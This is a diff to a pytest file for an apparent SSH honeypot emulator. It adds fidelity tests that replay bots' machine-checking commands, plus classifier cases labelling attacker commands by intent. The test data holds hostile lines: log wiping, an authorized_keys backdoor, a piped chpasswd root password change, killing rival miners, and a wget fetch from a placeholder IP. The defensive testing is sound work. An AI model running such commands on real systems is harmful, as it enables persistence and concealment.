@@ -126,7 +126,26 @@ def test_no_input_breaks_the_shell():
     assert len(Shell().answer("cat /proc/cpuinfo;" * 100_000)) < 100_000
 
 
+def test_a_visitor_cannot_fill_the_memory():
+    shell = Shell()
+    for i in range(1000):
+        shell.answer(f"echo {'A' * 3000} >> /tmp/{i}; echo {'A' * 3000} >> /tmp/0; mkdir /tmp/folder{i}")
+    assert len(shell.files) + len(shell.folders) < 60 and max(map(len, shell.files.values())) <= 2000
+    assert Shell().answer("ls /tmp") == ""  # the next visitor starts with a clean machine
+
+
 @pytest.mark.parametrize("line,reply", [
+    # The checks real bots made to see whether the machine was genuine
+    ('echo "321" > /var/tmp/.v; cat /var/tmp/.v | head -n 1; rm -rf /var/tmp/.v; cat /var/tmp/.v', "321\ncat: /var/tmp/.v: No such file or directory\n"),
+    ("echo -e '\\x47\\x72\\x6f\\x70/tmp' > /tmp/.n;   cat /tmp/.n;   rm -f /tmp/.n", "Grop/tmp\n"),
+    ("ls -lh $(which ls)", "-rwxr-xr-x 1 root root 136K Apr  5  2024 /usr/bin/ls\n"),
+    ("free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'", "1967 492 793 1 681 1474\n"),
+    ("cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'", "Intel(R) Xeon(R) CPU E5-2680 v4 @\n"),
+    ("/gisdfoewrsfdf", "-bash: /gisdfoewrsfdf: No such file or directory\n"),
+    ("echo key >> ~/.ssh/authorized_keys; cat .ssh/authorized_keys; ls; ls -a", "key\nnotes.txt\n.ssh\nnotes.txt\n"),
+    ("mkdir /tmp/a; cd /tmp/a; pwd", "/tmp/a\n"),
+    ("echo 'a > b' 2>/dev/null; echo x >> /tmp/y; echo y>>/tmp/y; cat /tmp/y; ls /tmp", "a > b\nx\ny\ny\n"),
+    ("echo x > /nowhere/y && whoami", "-bash: /nowhere/y: No such file or directory\n"),
     ("echo -e '\\x6F\\x6B'", "ok\n"),
     ("echo hi > /tmp/x", ""),
     ("cat /proc/cpuinfo | grep name | wc -l", "2\n"),
@@ -247,10 +266,15 @@ def test_the_whole_crowd_has_a_limit(tmp_path):
     ("cat /etc/passwd", ["Look around"]),
     ("history -c; rm -rf /var/log/auth.log", ["Hide the traces"]),
     ("pkill -9 xmrig; killall kdevtmpfsi", ["Remove rivals"]),
+    ('echo "321" > /var/tmp/.var03522123', ["Test the machine"]),
+    ("  echo -e '\\x47\\x72\\x6f\\x70/' > //.nippon;   cat //.nippon;   rm -f //.nippon", ["Test the machine"]),
+    ("echo -ne '" + "\\x7f" * 60 + "' > /tmp/a", ["Bring in a program"]),
+    ('echo "root hunter2" > /tmp/up.txt', []),
     ("echo hello", []),
     ("echo please provide an idea", []),
     ("cd /home; pwd", []),
-    ("crontab -l", []),
+    ("crontab -l", ["Look around"]),
+    ("echo \"root:x9\"|chpasswd|bash", ["Keep a way in"]),  # from a real attack, and missed by the first rules
     ("ls /tmp | grep wget", ["Look around"]),
     ("free -m; pkill miner; wget http://192.0.2.1/x", ["Look around", "Bring in a program", "Remove rivals"]),
 ])
@@ -286,7 +310,7 @@ def test_the_page_answers_like_the_honeypot(tmp_path, monkeypatch):
     rng = random.Random(1)
     pieces = [*"'\"\\;|&><~/-", "&&", "||", "echo -e", "echo -ne", "\\x41", "\\101", "cat", "head -n 2", "uname -", "uname -sm", "cd ..", "cd /var", "cd", "ls", "ls /etc", "grep a",
               "grep -v root", "grep -c", "wc", "wc -l", "tail -1", "sudo", "A=1", "busybox", "/etc/passwd", "notes.txt", "wget", "curl http://a.example/x", "wget 192.0.2.1:80/x", "/bin/", "free", "sort", "sh",
-              "constructor", "history -c", "chmod +x a", "exit", "id", "which curl", "authorized_keys", "2>&1", ">/dev/null", "é"]
+              "constructor", "history -c", "chmod +x a", "exit", "id", "which curl", "authorized_keys", "2>&1", ">/dev/null", "> /tmp/a", ">> /tmp/a", "cat /tmp/a", "rm /tmp/a", "rm -rf /tmp", "mkdir /tmp/b", "cd /tmp/b", "ls -l /tmp", "ls -a", "ls -la /tmp", "> /tmp/.a", ">> ~/.ssh/k", "$(which ls)", "awk '{print $2, $0}'", "crontab -l", "free -m", "é"]
     lines = [" ".join(rng.choices(pieces, k=rng.randint(1, 9))) for _ in range(3000)]
     run = subprocess.run(["node", PROJECT / "compare.mjs"], input=json.dumps(lines), capture_output=True, text=True)
     assert run.returncode == 0, run.stderr
